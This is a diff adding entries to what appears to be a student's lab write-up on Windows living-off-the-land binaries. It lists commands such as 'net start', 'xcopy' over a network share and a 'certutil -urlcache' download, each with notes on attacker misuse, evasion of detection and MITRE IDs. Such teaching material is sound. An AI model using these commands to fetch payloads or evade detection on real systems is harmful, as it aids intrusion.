@@ -114,3 +114,26 @@ Screenshot:
 Explanation: Wmic is a normal, though deprecated, tool.  In this case, an attacker could easily use it to execute malicious code on the machine.  Because it is a normal utility, it is likely to blend into typical system logs and whatnot more easily as well.
 MITRE: T1047
 
+Command: net start spooler
+Screenshot: 
+<img width="434" height="81" alt="Screenshot 2026-09-18 at 11 20 01 PM" src="https://github.com/user-attachments/assets/3674fcbd-8a1a-4f46-8077-ccfba9984d61" />
+Explanation: Net start typically allows users to start services.  However, like in the last lab, it could potentially be used to start replaced services or new ones with malicious code.  Since this is an entirely typical command with standard and non suspisious logs, it isn't likely the system would immediately flag anything wrong, and a system administrator might overlook it as well.
+MITRE: T1007  
+
+COmmand: xcopy \\localhost\c$\temp\test.txt C:\temp\xcopy-test.txt
+Screenshot: 
+<img width="643" height="150" alt="Screenshot 2026-09-18 at 11 54 03 PM" src="https://github.com/user-attachments/assets/b9097302-5edb-4700-975f-cd1613af9ffe" />
+Explanation: Xcopy can, for whatever reason, copy files across the network.  As such, an attacker with access to a device on the same network could use this to transfer files out or move them into for usage.  As this is a built in binary, again, it is dramatically less likely to trigger any detection than a custom made script for the same use.
+MItRE: T1105
+
+Command: certutil -urlcache -split -f https://example.com/ C:\temp\example.html
+Screenshot: Giving an 'Access is Denied' error for some reason whenever I use this command.  Cannot determine why as I am using an admin window
+Explanation: Certutil, like xcopy, has odd usages that I don't quite understand.  In this case, certutil can actually download full files off of websites.  This could be used to grab a file off of a c2 for usage on this device.
+
+Which LOLBin can download files without triggering typical firewall alerts?: Likely certutil.  It's the most irregular way to download something, and I would imagine it might use a different request/reply header than many of the others since it's intended for certificates.
+
+How can regsvr32.exe execute code without writing files to disk?: regsrv32 can be used to execute scriptlet contents off of a URL instead of something actually saved to disk, this removing the need to fully download a script as a file or write it up yourself.
+
+Why is msbuild.exe dangerous in environments with .NET installed?: Because msbuild allows users to compile and run arbitrary C code without actually compiling it in a standard way such as via VSCode.
+
+# Task 4:
